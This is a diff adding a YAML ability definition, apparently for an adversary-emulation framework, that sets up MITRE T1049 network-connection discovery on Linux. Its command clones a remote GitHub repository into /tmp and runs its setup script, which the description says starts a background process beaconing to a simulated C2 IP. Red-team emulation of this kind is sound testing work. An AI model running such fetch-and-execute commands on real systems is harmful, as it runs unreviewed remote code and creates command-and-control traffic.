@@ -1,0 +1,14 @@
+id: req-t1049
+name: T1049 System Network Connections Discovery Setup
+description: Starts a background process that continuously beacons out to a simulated C2 IP.
+tactic: discovery
+technique_id: T1049
+technique_name: System Network Connections Discovery
+sub_technique: 
+tag: mitre
+executors:
+- name: sh
+  platform: linux
+  command: rm -rf /tmp/Disc_Repo; git clone https://github.com/hacktifytechnologies/Discovery.git /tmp/Disc_Repo; chmod +x /tmp/Disc_Repo/T1049-System_Network_Connections_Discovery/setup.sh; /tmp/Disc_Repo/T1049-System_Network_Connections_Discovery/setup.sh
+  payloads: []
+  parsers: []
